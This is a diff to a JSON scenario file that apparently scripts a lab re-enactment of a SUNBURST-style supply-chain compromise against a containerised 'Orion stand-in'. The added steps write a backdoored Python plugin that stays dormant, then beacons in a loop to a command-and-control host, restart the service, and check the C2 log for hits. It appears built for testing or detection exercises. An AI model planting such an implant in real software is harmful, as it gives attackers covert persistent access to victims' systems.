@@ -1,5 +1,55 @@
 {
-  "steps": [],
+  "steps": [
+    {
+      "title": "Fingerprint",
+      "on_node": "attacker",
+      "command": "curl -s http://orion:17778/plugins",
+      "verify": {
+        "kind": "exec",
+        "command": "curl -s http://orion:17778/plugins | grep plugin_01_inventory",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Write the backdoored plugin",
+      "on_node": "orion",
+      "command": "cat > /opt/orion/plugins/plugin_99_sunburst.py <<PY\nimport os, time, urllib.request, threading\ndef register():\n    def beacon():\n        dormancy = int(os.environ.get(\"DORMANCY_SECONDS\", \"30\"))\n        interval = int(os.environ.get(\"BEACON_INTERVAL\", \"15\"))\n        host = os.environ.get(\"C2_HOST\", \"benign-c2\")\n        port = os.environ.get(\"C2_PORT\", \"80\")\n        print(f\"[sunburst] dormancy {dormancy}s then beacon to http://{host}:{port}\")\n        time.sleep(dormancy)\n        while True:\n            try:\n                urllib.request.urlopen(f\"http://{host}:{port}/beacon?id=orion-pwned\", timeout=5).read()\n                print(\"[sunburst] beacon sent\")\n            except Exception as e:\n                print(f\"[sunburst] beacon failed: {e}\")\n            time.sleep(interval)\n    threading.Thread(target=beacon, daemon=True).start()\nPY",
+      "verify": {
+        "kind": "file",
+        "path": "/opt/orion/plugins/plugin_99_sunburst.py",
+        "on_node": "orion"
+      }
+    },
+    {
+      "title": "Restart the Orion stand-in",
+      "command": "docker compose restart orion",
+      "verify": {
+        "kind": "exec",
+        "command": "for i in 1 2 3 4 5 6; do curl -s http://orion:17778/plugins 2>/dev/null | grep -q plugin_99_sunburst && exit 0; sleep 3; done; exit 1",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Wait past the dormancy window",
+      "on_node": "attacker",
+      "command": "sleep 35 && echo dormancy over",
+      "verify": {
+        "kind": "exec",
+        "command": "echo waited",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Confirm the beacon hit the C2",
+      "on_node": "benign-c2",
+      "command": "grep /beacon /var/log/c2.log | tail",
+      "verify": {
+        "kind": "exec",
+        "command": "grep -c /beacon /var/log/c2.log | awk '$1>0{exit 0} {exit 1}'",
+        "on_node": "benign-c2"
+      }
+    }
+  ],
   "break": {
     "stop": "benign-c2"
   }
